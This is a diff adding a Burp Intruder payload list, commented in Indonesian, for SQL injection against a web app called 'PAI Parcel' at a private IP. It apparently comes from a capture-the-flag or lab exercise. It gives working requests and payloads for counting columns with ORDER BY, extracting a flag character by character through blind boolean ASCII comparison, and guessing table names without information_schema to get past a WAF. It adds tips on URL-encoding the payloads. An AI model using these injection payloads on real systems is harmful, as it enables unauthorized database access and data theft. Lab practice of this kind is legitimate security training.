@@ -1,0 +1,171 @@
+# ============================================================================
+# PAI Parcel — payload list untuk Burp Intruder
+# Target : http://10.183.15.120:8103/index.php
+# Kirim dari Repeater: Ctrl+I (Send to Intruder)
+# ============================================================================
+
+
+# ============================================================================
+# SERANGAN A — hitung jumlah kolom (ORDER BY)
+# ----------------------------------------------------------------------------
+# Request (satu posisi, Attack type: Sniper):
+#   Clear § dulu, lalu sorot HANYA angka setelah "order by".
+#
+#   GET /index.php?no=1+order+by+§§ HTTP/1.1
+#   Host: 10.183.15.120:8103
+#
+# Tab Options -> Grep - Match  : Tracking result
+#
+# Hasil nyata:
+#   payload 1 -> Track result = 1  (kolom 1 ada)
+#   payload 2 -> Track result = 0  (error "Unknown column '2'")
+#
+# Payloads (Simple list):
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+
+
+# ============================================================================
+# SERANGAN B — blind boolean, ekstraksi karakter flag (fallback tanpa UNION)
+# ----------------------------------------------------------------------------
+# Request (Attack type: Cluster bomb):
+#
+#   GET /index.php?no=1001+and+ascii(substring((select+event+from+audit_log+where+id%3D2),§1§,1))%3D§a§ HTTP/1.1
+#   Host: 10.183.15.120:8103
+#
+# Tab Options -> Grep - Match : In transit
+#
+# Payload set 2 memakai KODE ASCII (bukan huruf ber-tanda kutip) supaya
+# payload tidak perlu escaping: 95=_ 123={ 125=} 48-57=0-9 97-122=a-z.
+#
+# Payload set 1 (posisi karakter, 1..32):
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+# (kombinasikan dengan payload set 2 di bawah, mode Cluster bomb)
+#
+# Payload set 2 (kode ASCII kandidat karakter):
+95
+123
+125
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+97
+98
+99
+100
+101
+102
+103
+104
+105
+106
+107
+108
+109
+110
+111
+112
+113
+114
+115
+116
+117
+118
+119
+120
+121
+122
+
+
+# ============================================================================
+# SERANGAN C — enumerasi nama tabel tanpa information_schema
+# (cadangan bila information_schema difilter WAF)
+# ----------------------------------------------------------------------------
+# Request:
+#
+#   GET /index.php?no=1001+and+1%3D1+and+exists(select+1+from+§table§) HTTP/1.1
+#
+# Grep - Match : In transit
+#
+parcels
+audit_log
+users
+user
+admin
+admins
+accounts
+flags
+flag
+secrets
+logs
+sessions
+tracking
+trackings
+deliveries
+shipments
+staff
+customers
+orders
+metadata
+config
+settings
+
+
+# ============================================================================
+# CATATAN URL-ENCODING (Burp Decoder / Ctrl+U)
+# ----------------------------------------------------------------------------
+#   spasi  -> +      (aman di query string)
+#   '      -> %27
+#   #      -> %23    <- WAJIB, kalau tidak, dianggap fragment dan payload
+#                      setelahnya tidak dikirim ke server
+#   =      -> %3D    (opsional, hanya bila merusak parsing Repeater)
+#   ( ) ,  -> %28 %29 %2C (opsional)
+#
+# Jangan encode `+` dua kali: `+` di URL = spasi, jadi `1001+and+1%3D1`
+# sudah benar dan tidak boleh jadi `%2B` kecuali memang ingin literal '+'.
